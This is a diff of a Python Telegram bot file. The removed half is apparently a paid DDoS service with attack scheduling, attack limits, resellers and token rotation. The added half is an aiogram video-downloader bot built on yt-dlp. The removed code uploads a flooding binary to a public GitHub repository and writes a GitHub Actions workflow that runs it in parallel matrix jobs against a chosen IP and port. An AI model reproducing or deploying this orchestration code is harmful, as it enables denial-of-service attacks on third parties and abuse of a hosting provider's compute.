-    conn.close()
-    logger.info(f"Cleaned up {deleted} old records")
-
-def cleanup_expired_users():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT user_id, expiry FROM users WHERE role = "user"')
-    users = cursor.fetchall()
-    removed = 0
-    for user_id, expiry in users:
-        if expiry != "LIFETIME":
-            try:
-                expiry_time = float(expiry)
-                if time.time() > expiry_time:
-                    cursor.execute('DELETE FROM users WHERE user_id = ?', (user_id,))
-                    removed += 1
-            except:
-                pass
-    conn.commit()
-    conn.close()
-    logger.info(f"Removed {removed} expired users")
-
-def check_scheduled_attacks():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    current_time = time.time()
-    cursor.execute('''
-        SELECT id, user_id, ip, port, duration, method
-        FROM scheduled_attacks
-        WHERE scheduled_time <= ? AND executed = 0
-    ''', (current_time,))
-    attacks = cursor.fetchall()
-    for attack_id, user_id, ip, port, duration, method in attacks:
-        logger.info(f"Executing scheduled attack {attack_id} for user {user_id}")
-        cursor.execute('UPDATE scheduled_attacks SET executed = 1 WHERE id = ?', (attack_id,))
-    conn.commit()
-    conn.close()
-
-def send_renewal_reminders():
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    current_time = time.time()
-    reminder_time = current_time + (24 * 60 * 60)
-    cursor.execute('''
-        SELECT user_id, username, expiry
-        FROM users
-        WHERE expiry != "LIFETIME" AND CAST(expiry AS REAL) BETWEEN ? AND ?
-    ''', (current_time, reminder_time))
-    users = cursor.fetchall()
-    conn.close()
-    return users
-
-def run_scheduled_tasks():
-    schedule.every().day.at("00:00").do(cleanup_old_data)
-    schedule.every().day.at("01:00").do(cleanup_expired_users)
-    schedule.every(5).minutes.do(check_scheduled_attacks)
-    schedule.every().day.at("12:00").do(send_renewal_reminders)
-    
-    monitor_thread = threading.Thread(target=monitor_auto_attacks_background, daemon=True)
-    monitor_thread.start()
-    
-    while True:
-        schedule.run_pending()
-        time.sleep(60)
-
-def save_binary_file(binary_content):
+def _bootstrap_ytdlp():
+    """yt-dlp পুরনো হয়ে গেলে YouTube/Instagram 'DownloadError' দেয় — তাই বুট হওয়ার আগে লেটেস্টে আপডেট করা হয়
+    (৬ ঘণ্টায় একবার)। নেট না থাকলে চুপচাপ স্কিপ করে।"""
+    if os.environ.get("AUTO_UPDATE_YTDLP", "1") != "1":
+        return
+    marker = os.path.join(DATA_DIR, ".ytdlp_updated")
     try:
-        with open(BINARY_STORAGE_PATH, 'wb') as f:
-            f.write(binary_content)
-        return True
-    except Exception as e:
-        logger.error(f"Error saving binary: {e}")
+        if time.time() - os.path.getmtime(marker) < 6 * 3600:
+            return
+    except OSError:
+        pass
+    try:
+        subprocess.run([sys.executable, "-m", "pip", "install", "-U", "--pre", "--quiet", "--disable-pip-version-check",
+                        "yt-dlp[default]"], timeout=240, check=False, capture_output=True)
+    except Exception:
+        pass
+    try:
+        with open(marker, "w") as f:
+            f.write(str(time.time()))
+    except OSError:
+        pass
+
+
+_bootstrap_ytdlp()
+
+from aiogram import Bot, Dispatcher, F, BaseMiddleware
+from aiogram.client.default import DefaultBotProperties
+from aiogram.client.session.aiohttp import AiohttpSession
+from aiogram.client.session.middlewares.base import BaseRequestMiddleware
+from aiogram.enums import ParseMode
+from aiogram.exceptions import TelegramBadRequest, TelegramRetryAfter
+from aiogram.filters import Command, CommandStart, StateFilter
+from aiogram.fsm.context import FSMContext
+from aiogram.fsm.state import State, StatesGroup
+from aiogram.fsm.storage.memory import MemoryStorage
+from aiogram.types import (FSInputFile, BufferedInputFile, Message, CallbackQuery, ErrorEvent, ReplyKeyboardMarkup,
+                           KeyboardButton, InlineKeyboardMarkup, InlineKeyboardButton, BotCommand,
+                           BotCommandScopeChat)
+import aiohttp
+import yt_dlp
+
+logging.basicConfig(level=logging.INFO)
+log = logging.getLogger("bot")
+
+
+# ====================== CONFIG LOADING ======================
+def _parse_owner_ids():
+    ids = []
+    sources = [OWNER_IDS_INLINE] + [os.environ.get(k, "") for k in ("OWNER_ID", "OWNER_ID2", "OWNER_ID_2", "OWNER_IDS")]
+    for src in sources:
+        toks = src if isinstance(src, (list, tuple, set)) else re.findall(r"-?\d+", str(src))
+        for t in toks:
+            try:
+                v = int(t)
+            except (TypeError, ValueError):
+                continue
+            if v and v not in ids:
+                ids.append(v)
+    if not ids:
+        raise SystemExit("❌ কোনো OWNER ID নেই। ফাইলের উপরের CONFIG অংশে OWNER_IDS_INLINE = [আপনার_ID] লিখুন "
+                         "(অথবা OWNER_ID variable দিন)।")
+    return tuple(ids)
+
+
+BOT_TOKEN = (BOT_TOKEN_INLINE or os.environ.get("BOT_TOKEN", "")).strip()
+if not BOT_TOKEN:
+    raise SystemExit("❌ BOT_TOKEN নেই। CONFIG অংশে BOT_TOKEN_INLINE বসান অথবা BOT_TOKEN variable দিন।")
+OWNER_LIST = _parse_owner_ids()
+OWNER_IDS = frozenset(OWNER_LIST)
+OWNER_ID = OWNER_LIST[0]
+DEV_CONTACT = os.environ.get("DEV_CONTACT", DEV_CONTACT_INLINE).strip() or "@your_username_here"
+PROXY_URL = (os.environ.get("PROXY_URL", "") or PROXY_INLINE).strip()
+COBALT_API = (os.environ.get("COBALT_API_URL", "") or COBALT_API_INLINE).strip()
+COBALT_KEY = (os.environ.get("COBALT_API_KEY", "") or COBALT_KEY_INLINE).strip()
+LOCAL_API = os.environ.get("LOCAL_BOT_API", "").strip()
+IG_API = (os.environ.get("IG_API_URL", "") or IG_API_INLINE).strip()
+IG_API_KEY = (os.environ.get("IG_API_KEY", "") or IG_API_KEY_INLINE).strip()
+MAX_UPLOAD_MB = float(os.environ.get("MAX_UPLOAD_MB", "1900" if LOCAL_API else "48"))
+MAX_UPLOAD_BYTES = int(MAX_UPLOAD_MB * 1024 * 1024)
+MAX_PARALLEL = max(1, int(os.environ.get("MAX_PARALLEL", "3")))
+DL_DIR = os.path.join(DATA_DIR, "downloads")
+os.makedirs(DL_DIR, exist_ok=True)
+COOKIES_UPLOADED = os.path.join(DATA_DIR, "cookies.txt")
+BOOT_TIME = time.time()
+FFMPEG = shutil.which("ffmpeg")
+def _find_js():
+    local = os.path.join(os.path.dirname(sys.executable), "deno")      # pip install deno → venv/bin/deno
+    for n in ("deno", "node", "bun", "quickjs"):
+        p = shutil.which(n) or (local if n == "deno" and os.path.isfile(local) else None)
+        if p:
+            return n, p
+    return None, None
+
+
+JS_RUNTIME, JS_PATH = _find_js()
+HAS_EJS_PKG = importlib.util.find_spec("yt_dlp_ejs") is not None
+BOT_USERNAME = [""]
+
+
+def is_owner(uid):
+    try:
+        return int(uid) in OWNER_IDS
+    except (TypeError, ValueError):
         return False
 
-def load_binary_file():
+
+async def notify_owners(bot, *args, **kwargs):
+    for oid in OWNER_IDS:
+        try:
+            await bot.send_message(oid, *args, **kwargs)
+        except Exception:
+            log.warning("could not notify owner %s", oid, exc_info=True)
+
+
+def h(x):
+    return html.escape(str(x))
+
+
+def norm(e):
+    return str(e).replace("\ufe0f", "")
+
+
+def ytdlp_version():
     try:
-        if os.path.exists(BINARY_STORAGE_PATH):
-            with open(BINARY_STORAGE_PATH, 'rb') as f:
-                return f.read()
-    except Exception as e:
-        logger.error(f"Error loading binary: {e}")
+        return importlib.metadata.version("yt-dlp")
+    except Exception:
+        try:
+            return yt_dlp.version.__version__
+        except Exception:
+            return "?"
+
+
+import importlib.metadata  # noqa: E402
+
+
+# ====================== DB ======================
+db = sqlite3.connect(os.path.join(DATA_DIR, "data.db"))
+db.executescript("""
+CREATE TABLE IF NOT EXISTS users(user_id INTEGER PRIMARY KEY, name TEXT, username TEXT, status TEXT);
+CREATE TABLE IF NOT EXISTS downloads(id INTEGER PRIMARY KEY AUTOINCREMENT, user_id INTEGER, platform TEXT,
+                                     url TEXT, ok INTEGER, size_mb REAL, created INTEGER);
+CREATE TABLE IF NOT EXISTS premium(emoji TEXT PRIMARY KEY, cid TEXT);
+CREATE TABLE IF NOT EXISTS settings(key TEXT PRIMARY KEY, value TEXT);
+""")
+
+
+def _ensure_col(table, col, decl):
+    cols = [r[1] for r in db.execute(f"PRAGMA table_info({table})").fetchall()]
+    if col not in cols:
+        db.execute(f"ALTER TABLE {table} ADD COLUMN {col} {decl}")
+
+
+_ensure_col("users", "joined", "INTEGER")
+_ensure_col("users", "last_seen", "INTEGER")
+_ensure_col("downloads", "err", "TEXT")
+_ensure_col("downloads", "kind", "TEXT")
+_ensure_col("downloads", "took", "REAL")
+db.commit()
+
+SET = {k: v for k, v in db.execute("SELECT key, value FROM settings").fetchall()}
+DEFAULTS = {"bold": "1", "open_access": "1", "maintenance": "0", "maint_msg": "", "notify_dl": "1",
+            "fwd_owner": "1", "daily_limit": "0", "p_youtube": "1", "p_tiktok": "1", "p_instagram": "1",
+            "p_facebook": "1", "p_other": "1"}
+
+
+def setting(key, default=None):
+    return SET.get(key, DEFAULTS.get(key, default if default is not None else "0"))
+
+
+def set_setting(key, val):
+    SET[key] = str(val)
+    db.execute("INSERT OR REPLACE INTO settings(key,value) VALUES(?,?)", (key, str(val)))
+    db.commit()
+
+
+def flag(key):
+    return setting(key) == "1"
+
+
+def count(sql, *a):
+    return db.execute(sql, a).fetchone()[0] or 0
+
+
+PREMIUM = {}
+for _e, _c in db.execute("SELECT emoji, cid FROM premium").fetchall():
+    PREMIUM[norm(_e)] = _c
+
+
+def log_dl(uid, platform, url, ok, size_mb, err=None, kind="video", took=0):
+    db.execute("INSERT INTO downloads(user_id,platform,url,ok,size_mb,created,err,kind,took) VALUES(?,?,?,?,?,?,?,?,?)",
+               (uid, platform, url[:300], 1 if ok else 0, size_mb or 0, int(time.time()), (err or "")[:300], kind, took))
+    db.commit()
+
+
+def day_start():
+    return int(time.time()) // 86400 * 86400
+
+
+def today_count(uid):
+    return count("SELECT COUNT(*) FROM downloads WHERE user_id=? AND ok=1 AND created>=?", uid, day_start())
+
+
+# ====================== premium emoji (পুরো সিস্টেম — main(2) থেকে) ======================
+# /setemoji  → একটা মেসেজে এই ক্রমে প্রিমিয়াম ইমোজি পাঠান
+# /setpack   → একটা emoji-pack লিংক দিলেই পুরো বট প্রিমিয়াম হয়ে যায়
+# /emojimanager → এক এক স্লট আলাদা করে বদলান
+SLOTS = [
+    ("▶️", "YouTube"), ("🎵", "TikTok"), ("📸", "Instagram"), ("📘", "Facebook"), ("🌐", "More sites"),
+    ("🔐", "Admin"), ("👑", "Owner"), ("📥", "Requests"), ("👥", "Users"), ("🚫", "Ban"),
+    ("📢", "Broadcast"), ("📊", "Stats"), ("⚙️", "Settings"), ("👨‍💻", "Developer"),
+    ("✅", "Success"), ("❌", "Failed"), ("⏳", "Working"), ("🟢", "Online / ON"), ("🔴", "Offline / OFF"),
+    ("🔑", "Login"), ("🔙", "Back"), ("🎉", "Celebrate"), ("💎", "Premium"), ("🔗", "Link"),
+    ("📎", "Attachment"), ("📩", "Inbox"), ("🧹", "Clear"), ("🔛", "Toggle on"), ("🔚", "Toggle off"),
+    ("🕒", "Uptime"), ("🏓", "Ping"), ("ℹ️", "About"), ("📜", "Recent"), ("✦", "Header sparkle"),
+    ("⚠️", "Warning"), ("🎬", "Video"), ("⬅", "Prev"), ("➡", "Next"), ("🎧", "Audio / MP3"),
+    ("📦", "File size"), ("🎞", "Quality"), ("⏱", "Duration"), ("🔄", "Update"), ("🍪", "Cookies"),
+    ("🧪", "Test"), ("🛠", "Tools"), ("🔔", "Notify"), ("🔍", "Find"), ("👤", "User"), ("🔒", "Private"),
+    ("⛔", "Blocked"), ("❎", "Cancelled"), ("♻️", "Reset"), ("✨", "Sparkle"), ("🚀", "Fast"),
+    ("📨", "Contact"), ("🆔", "ID"), ("🔠", "Bold"), ("🛡", "Maintenance"), ("🎛", "Controls"),
+    ("🆘", "Help"), ("📈", "My stats"), ("🔥", "Fire"), ("💾", "Export"), ("📤", "Upload"),
+    ("🗑", "Delete"), ("🔓", "Open access"), ("🌍", "Region"), ("🔞", "Age"), ("©️", "Copyright"),
+    ("🔁", "Retry"), ("📌", "Pin"), ("📡", "Network"), ("🧊", "Cache"), ("📅", "Today"), ("🏆", "Top"),
+]
+
+
+def split_icon(label):
+    nl = norm(label)
+    for e, cid in PREMIUM.items():
+        if nl.startswith(e):
+            return nl[len(e):].strip(), cid
+    return label, None
+
+
+def ibtn(label, data, style=None):
+    text, icon = split_icon(label)
+    return InlineKeyboardButton(text=text, callback_data=data, style=style, icon_custom_emoji_id=icon)
+
+
+def ikb(*rows):
+    """rows of (label, callback_data[, style]); style = primary | success | danger"""
+    return InlineKeyboardMarkup(inline_keyboard=[[ibtn(*b) for b in r] for r in rows])
+
+
+def rbtn(label, style=None):
+    e, name = label.split(" ", 1)
+    text = name if norm(e) in PREMIUM else label
+    return KeyboardButton(text=text, style=style, icon_custom_emoji_id=PREMIUM.get(norm(e)))
+
+
+def ANY(label):
+    return F.text.in_({label, label.split(" ", 1)[1]})
+
+
+B_YT, B_TT, B_IG, B_FB = "▶️ YouTube", "🎵 TikTok", "📸 Instagram", "📘 Facebook"
+B_MORE, B_MYSTATS, B_HELP = "🌐 More Sites", "📈 My Stats", "🆘 Help"
+B_ADMIN, B_DEV, B_BACK = "🔐 Admin", "👨‍💻 Developer", "🔙 Back"
+B_SETTINGS, B_UPTIME, B_PING, B_ABOUT = "⚙️ Settings", "🕒 Uptime", "🏓 Ping", "ℹ️ About"
+
+PLAT = {"youtube": ("▶️", "YouTube"), "tiktok": ("🎵", "TikTok"), "instagram": ("📸", "Instagram"),
+        "facebook": ("📘", "Facebook"), "other": ("🌐", "More sites")}
+
+
+def hd(icon, title, sub=""):
+    return f"✦ {icon} <b>{title.upper()}</b> ✦" + (f"\n<i>{sub}</i>" if sub else "") + "\n▬▬▬▬▬▬▬▬▬▬▬▬\n\n"
+
+
+def tree(*lines, expand=False):
+    lines = [l for l in lines if l]
+    tag = "blockquote expandable" if expand else "blockquote"
+    return f"<{tag}>" + "\n".join(lines) + f"</{tag.split()[0]}>"
+
+
+def kb(uid):
+    rows = [[rbtn(B_YT, "danger"), rbtn(B_TT, "primary")],
+            [rbtn(B_IG, "primary"), rbtn(B_FB, "primary")],
+            [rbtn(B_MYSTATS, "primary"), rbtn(B_HELP, "success")]]
+    if is_owner(uid):
+        rows.append([rbtn(B_ADMIN, "danger"), rbtn(B_SETTINGS, "primary")])
+    rows.append([rbtn(B_DEV, "primary")])
+    return ReplyKeyboardMarkup(resize_keyboard=True, keyboard=rows)
+
+
+def back_kb():
+    return ReplyKeyboardMarkup(resize_keyboard=True, keyboard=[[rbtn(B_BACK, "danger")]])
+
+
+_CAPTION_METHODS = {"SendVideo", "SendAudio", "SendDocument", "SendPhoto", "EditMessageCaption"}
+_TEXT_METHODS = {"SendMessage", "EditMessageText"}
+
+
+def _field_of(method):
+    n = type(method).__name__
+    if n in _TEXT_METHODS:
+        return "text"
+    if n in _CAPTION_METHODS:
+        return "caption"
     return None
 
-def upload_binary_to_repo(token, repo_name, binary_content):
-    try:
-        g = Github(token)
-        repo = g.get_repo(repo_name)
+
+class PremiumMW(BaseRequestMiddleware):
+    """আউটগোয়িং মেসেজ/ক্যাপশনের সাধারণ ইমোজিকে প্রিমিয়াম (custom) ইমোজি বানায়।
+    Self-healing: Telegram কোনো ID reject করলে (ENTITY_TEXT_INVALID) ওই ইমোজি বাদ দিয়ে plain text-এ আবার পাঠায়।"""
+
+    async def __call__(self, make_request, bot, method):
+        field = _field_of(method)
+        val = getattr(method, field, None) if field else None
+        original = val if isinstance(val, str) else None
+        used = []
+        if PREMIUM and original:
+            pat = re.compile("(" + "|".join(re.escape(k) for k in sorted(PREMIUM, key=len, reverse=True)) + ")\ufe0f?")
+
+            def _sub(mo):
+                emoji, cid = mo.group(1), PREMIUM[mo.group(1)]
+                used.append((emoji, cid))
+                return f'<tg-emoji emoji-id="{cid}">{emoji}</tg-emoji>'
+
+            setattr(method, field, pat.sub(_sub, original))
         try:
-            existing = repo.get_contents(BINARY_FILE_NAME)
-            repo.update_file(BINARY_FILE_NAME, "Update binary", binary_content, existing.sha, branch="main")
-            return True, "Updated"
-        except:
-            repo.create_file(BINARY_FILE_NAME, "Upload binary", binary_content, branch="main")
-            return True, "Created"
-    except Exception as e:
-        return False, str(e)
+            return await make_request(bot, method)
+        except TelegramBadRequest as e:
+            if "ENTITY_TEXT_INVALID" in str(e) and original is not None:
+                for emoji, cid in used:
+                    if PREMIUM.get(emoji) == cid:
+                        PREMIUM.pop(emoji, None)
+                        db.execute("DELETE FROM premium WHERE emoji=? AND cid=?", (emoji, cid))
+                db.commit()
+                setattr(method, field, original)
+                return await make_request(bot, method)
+            raise
 
-def create_repository(token, repo_name="flash-tg1"):
-    try:
-        g = Github(token)
-        user = g.get_user()
-        try:
-            repo = user.get_repo(repo_name)
-            return repo, False
-        except:
-            repo = user.create_repo(repo_name, description="Bot Repository", private=False, auto_init=False)
-            return repo, True
-    except Exception as e:
-        raise Exception(f"Failed to create repository: {e}")
 
-def update_yml_file(token, repo_name, ip, port, duration, method):
-    time_val = int(duration)
-    yml_content = f"""name: flash-tg fucker
-on: [push]
-jobs:
-  stage-0:
-    runs-on: ubuntu-22.04
-    strategy:
-      matrix:
-        n: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25]
-    steps:
-      - uses: actions/checkout@v3
-      - run: chmod +x neo
-      - run: ./neo {ip} {port} 10
-  stage-1:
-    needs: stage-0
-    runs-on: ubuntu-22.04
-    strategy:
-      matrix:
-        n: [1-25]
-    steps:
-      - uses: actions/checkout@v3
-      - run: chmod +x neo
-      - run: ./neo {ip} {port} {time_val}
-  stage-2-calc:
-    needs: stage-0
-    runs-on: ubuntu-latest
-    outputs:
-      matrix_list: ${{{{ steps.calc.outputs.matrix_list }}}}
-    steps:
-      - id: calc
-        run: |
-          NUM_JOBS=$(( {time_val} / 10 ))
-          if [ $NUM_JOBS -lt 1 ]; then NUM_JOBS=1; fi
-          ARRAY=$(seq 1 $NUM_JOBS | jq -R . | jq -s -c .)
-          echo "matrix_list=$ARRAY" >> $GITHUB_OUTPUT
-  stage-2-sequential:
-    needs: [stage-0, stage-2-calc]
-    runs-on: ubuntu-22.04
-    strategy:
-      max-parallel: 1
-      matrix:
-        iteration: ${{{{ fromJson(needs.stage-2-calc.outputs.matrix_list) }}}}
-    steps:
-      - uses: actions/checkout@v3
-      - name: Sequential Attack
-        run: |
-          chmod +x neo
-          ./neo {ip} {port} 10
-"""
-    try:
-        g = Github(token)
-        repo = g.get_repo(repo_name)
-        try:
-            file_content = repo.get_contents(YML_FILE_PATH)
-            repo.update_file(YML_FILE_PATH, f"Update {method}", yml_content, file_content.sha)
-        except:
-            repo.create_file(YML_FILE_PATH, f"Create {method}", yml_content)
-        return True
-    except Exception as e:
-        logger.error(f"Error: {e}")
-        return False
+_BOLD_MAP = {}
+for _i, _c in enumerate("ABCDEFGHIJKLMNOPQRSTUVWXYZ"):
+    _BOLD_MAP[_c] = chr(0x1D400 + _i)
+for _i, _c in enumerate("abcdefghijklmnopqrstuvwxyz"):
+    _BOLD_MAP[_c] = chr(0x1D41A + _i)
+for _i, _c in enumerate("0123456789"):
+    _BOLD_MAP[_c] = chr(0x1D7CE + _i)
+_DEV_ESC = html.escape(DEV_CONTACT)
+# বোল্ড হবে না: HTML ট্যাগ, <code>/<pre>/<a>, লিংক, @username, HTML entity (&amp; ইত্যাদি), dev contact
+_PROTECT_RE = re.compile(r"(<pre>.*?</pre>|<code>.*?</code>|<a .*?</a>|<[^>]+>|https?://[^\s<]+|@[A-Za-z0-9_]{3,32}"
+                         r"|&#?\w+;|" + re.escape(_DEV_ESC) + r")", re.S)
 
-def instant_stop_all_jobs(token, repo_name):
-    try:
-        g = Github(token)
-        repo = g.get_repo(repo_name)
-        total_cancelled = 0
-        for status in ['queued', 'in_progress', 'pending']:
-            try:
-                workflows = repo.get_workflow_runs(status=status)
-                for workflow in workflows:
-                    try:
-                        workflow.cancel()
-                        total_cancelled += 1
-                    except:
-                        pass
-            except:
-                pass
-        return total_cancelled
-    except Exception as e:
-        logger.error(f"Error stopping jobs: {e}")
-        return 0
 
-def get_main_keyboard(user_id):
-    keyboard = []
-    keyboard.append([KeyboardButton("🎯 Launch Attack"), KeyboardButton("☠️ AUTO ATTACK")])
-    keyboard.append([KeyboardButton("🛑 STOP AUTO ATTACK"), KeyboardButton("📊 Check Status")])
-    keyboard.append([KeyboardButton("🛑 Stop Attack"), KeyboardButton("📜 Attack History")])
-    keyboard.append([KeyboardButton("🎁 Referral System"), KeyboardButton("📝 My Profile")])
-    if is_owner(user_id) or is_admin(user_id):
-        keyboard.append([KeyboardButton("👥 User Management"), KeyboardButton("⚙️ Bot Settings")])
-        keyboard.append([KeyboardButton("📈 Statistics"), KeyboardButton("📋 Activity Logs")])
-    if is_owner(user_id):
-        keyboard.append([KeyboardButton("👑 Owner Panel"), KeyboardButton("🔑 Token Management")])
-    keyboard.append([KeyboardButton("❓ Help")])
-    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
+def to_bold(text):
+    out = []
+    for part in _PROTECT_RE.split(text):
+        if _PROTECT_RE.fullmatch(part or ""):
+            out.append(part)
+        else:
+            out.append("".join(_BOLD_MAP.get(ch, ch) for ch in part))
+    return "".join(out)
 
-def get_user_management_keyboard():
-    keyboard = [
-        [KeyboardButton("➕ Add User"), KeyboardButton("➖ Remove User")],
-        [KeyboardButton("🔍 Search Users"), KeyboardButton("🚫 Ban User")],
-        [KeyboardButton("✅ Unban User"), KeyboardButton("📋 Users List")],
-        [KeyboardButton("⏳ Pending Requests"), KeyboardButton("🔑 Generate Trial")],
-        [KeyboardButton("📤 Export Users"), KeyboardButton("📥 Import Users")],
-        [KeyboardButton("« Back to Main Menu")]
-    ]
-    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
 
-def get_owner_panel_keyboard():
-    keyboard = [
-        [KeyboardButton("👑 Add Owner"), KeyboardButton("🗑️ Remove Owner")],
-        [KeyboardButton("💰 Add Reseller"), KeyboardButton("🗑️ Remove Reseller")],
-        [KeyboardButton("📋 Owners List"), KeyboardButton("💰 Resellers List")],
-        [KeyboardButton("📢 Broadcast"), KeyboardButton("📤 Upload Binary")],
-        [KeyboardButton("💾 Backup Database"), KeyboardButton("♻️ Restore Database")],
-        [KeyboardButton("💵 Revenue Report"), KeyboardButton("🎯 Set User Limit")],
-        [KeyboardButton("« Back to Main Menu")]
-    ]
-    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
+class BoldMW(BaseRequestMiddleware):
+    async def __call__(self, make_request, bot, method):
+        field = _field_of(method)
+        if field and flag("bold"):
+            v = getattr(method, field, None)
+            if isinstance(v, str) and v.strip():
+                setattr(method, field, to_bold(v))
+        return await make_request(bot, method)
 
-def get_bot_settings_keyboard():
-    keyboard = [
-        [KeyboardButton("🔧 Toggle Maintenance"), KeyboardButton("⏱️ Set Cooldown")],
-        [KeyboardButton("🎯 Set Max Attacks"), KeyboardButton("🚀 Max Concurrent")],
-        [KeyboardButton("🚫 Auto-Ban Threshold"), KeyboardButton("💬 Welcome Message")],
-        [KeyboardButton("⏰ Rate Limit"), KeyboardButton("🎁 Referral Bonus")],
-        [KeyboardButton("🧹 Cleanup Settings"), KeyboardButton("🎨 Attack Methods")],
-        [KeyboardButton("« Back to Main Menu")]
-    ]
-    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
 
-def get_token_management_keyboard():
-    keyboard = [
-        [KeyboardButton("➕ Add Token"), KeyboardButton("📋 List Tokens")],
-        [KeyboardButton("🗑️ Remove Token"), KeyboardButton("🏥 Check Health")],
-        [KeyboardButton("📊 Token Statistics"), KeyboardButton("🔄 Auto-Rotate")],
-        [KeyboardButton("⭐ Set Priority"), KeyboardButton("🧹 Remove Expired")],
-        [KeyboardButton("« Back to Main Menu")]
-    ]
-    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
+class S(StatesGroup):
+    wait_link = State()
+    broadcast = State()
+    emoji_pack = State()
+    emoji_one = State()
+    cookies = State()
+    find_user = State()
+    test_link = State()
 
-def get_statistics_keyboard():
-    keyboard = [
-        [KeyboardButton("📊 Attack Stats"), KeyboardButton("👥 User Stats")],
-        [KeyboardButton("💰 Revenue Report"), KeyboardButton("🔥 Top Users")],
-        [KeyboardButton("🎯 Success Rate"), KeyboardButton("🖥️ Server Performance")],
-        [KeyboardButton("« Back to Main Menu")]
-    ]
-    return ReplyKeyboardMarkup(keyboard, resize_keyboard=True)
 
-def get_cancel_keyboard():
-    return ReplyKeyboardMarkup([[KeyboardButton("❌ Cancel")]], resize_keyboard=True)
+# ====================== access control ======================
+ACCESS_PROMPT = (
+    "⏳ <b>Your access request is waiting for the owner's approval.</b>\n"
+    "আপনার রিকোয়েস্ট মালিকের অনুমোদনের অপেক্ষায় আছে — অনুমোদন হলেই জানিয়ে দেব।\n\n"
+    f"📨 Questions? Inbox {h(DEV_CONTACT)}"
+)
 
-async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_id = update.effective_user.id
-    if is_user_banned(user_id):
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('SELECT ban_reason FROM users WHERE user_id = ?', (user_id,))
-        reason = cursor.fetchone()
-        conn.close()
-        await update.message.reply_text(
-            f"🚫 **YOU ARE BANNED**\n"
-            f"━━━━━━━━━━━━━━━━━━━━\n"
-            f"Reason: {reason[0] if reason else 'No reason provided'}\n\n"
-            f"Contact admin to appeal."
-        )
-        return
-    maintenance = int(get_setting('maintenance_mode', '0'))
-    if maintenance and not (is_owner(user_id) or is_admin(user_id)):
-        await update.message.reply_text(
-            "🔧 **MAINTENANCE MODE**\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Bot is under maintenance.\n"
-            "Please wait until it's back."
-        )
-        return
-    if not can_user_attack(user_id):
-        conn = sqlite3.connect(DB_PATH)
-        cursor = conn.cursor()
-        cursor.execute('SELECT user_id FROM pending_users WHERE user_id = ?', (user_id,))
-        if not cursor.fetchone():
-            cursor.execute('''
-                INSERT INTO pending_users (user_id, username, request_date)
-                VALUES (?, ?, ?)
-            ''', (user_id, update.effective_user.username or f"user_{user_id}", 
-                  datetime.now().strftime("%Y-%m-%d %H:%M:%S")))
-            conn.commit()
-            cursor.execute('SELECT user_id FROM users WHERE role IN ("primary_owner", "owner")')
-            owners = cursor.fetchall()
-            for owner in owners:
+
+class Guard(BaseMiddleware):
+    async def __call__(self, handler, event, data):
+        u = getattr(event, "from_user", None)
+        if not u or u.is_bot:
+            return
+        is_msg = isinstance(event, Message)
+
+        async def say(t):
+            if is_msg:
+                await event.answer(t)
+            else:
+                await event.answer(re.sub(r"<[^>]+>", "", t)[:190], show_alert=True)
+
+        if is_owner(u.id):
+            return await handler(event, data)
+        if flag("maintenance"):
+            return await say(setting("maint_msg", "") or
+                             "🛠 <b>Maintenance mode</b>\nবটে এখন আপডেটের কাজ চলছে, একটু পরে আবার চেষ্টা করুন।")
+        row = db.execute("SELECT status FROM users WHERE user_id=?", (u.id,)).fetchone()
+        st = row[0] if row else None
+        if st == "banned":
+            return await say("⛔ You are permanently banned from this bot.")
+        if st != "approved" and flag("open_access"):
+            now = int(time.time())
+            db.execute("INSERT INTO users(user_id,name,username,status,joined,last_seen) VALUES(?,?,?,'approved',?,?) "
+                       "ON CONFLICT(user_id) DO UPDATE SET status='approved', last_seen=excluded.last_seen",
+                       (u.id, u.full_name, u.username or "", now, now))
+            db.commit()
+            if st is None:
                 try:
-                    await context.bot.send_message(
-                        chat_id=owner[0],
-                        text=f"🔥 **NEW ACCESS REQUEST**\n━━━━━━━━━━━━━━━━━━━━\n"
-                             f"User: @{update.effective_user.username or 'No username'}\n"
-                             f"ID: `{user_id}`\nUse User Management to approve"
-                    )
-                except:
+                    uname = f"@{h(u.username)}" if u.username else "—"
+                    await notify_owners(data["bot"], f"🔔 <b>New user joined</b>\n👤 {h(u.full_name)} · {uname} · 🆔 <code>{u.id}</code>")
+                except Exception:
                     pass
-        conn.close()
-        await update.message.reply_text(
-            "📋 **ACCESS REQUEST SENT**\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            "Your access request has been sent.\n"
-            "Please wait for approval.\n\n"
-            f"Your User ID: `{user_id}`"
-        )
-        return
-    conn = sqlite3.connect(DB_PATH)
-    cursor = conn.cursor()
-    cursor.execute('SELECT role FROM users WHERE user_id = ?', (user_id,))
-    result = cursor.fetchone()
-    conn.close()
-    if result:
-        role = result[0]
-        role_display = {
-            'primary_owner': '👑 PRIMARY OWNER',
-            'owner': '👑 OWNER',
-            'limited_owner': '👑 LIMITED OWNER',
-            'admin': '🛡️ ADMIN',
-            'reseller': '💰 RESELLER',
-            'user': '👤 USER'
-        }.get(role, '👤 USER')
-    else:
-        role_display = '👤 USER'
-    user_limit = get_user_attack_limit(user_id)
-    user_count = get_user_attack_count(user_id)
-    remaining = user_limit - user_count
-    welcome_msg = get_setting('welcome_message', 'Welcome to the Bot! 🚀')
-    message = (
-        f"🤖 **{welcome_msg}** 🤖\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n"
-        f"{role_display}\n"
-        f"━━━━━━━━━━━━━━━━━━━━\n\n"
-        f"🎯 **Remaining Attacks:** {remaining}/{user_limit}\n"
-        f"🚀 **Concurrent Attacks:** {len(current_attacks)}/{get_setting('max_concurrent_attacks', '3')}\n"
-        f"📊 **Status:** {'🟢 Ready' if len(current_attacks) == 0 else '🔴 Busy'}\n\n"
-        f"Use the buttons below:"
-    )
-    reply_markup = get_main_keyboard(user_id)
-    await update.message.reply_text(message, reply_markup=reply_markup)
-    log_activity(user_id, "start_command", "User started bot")
-
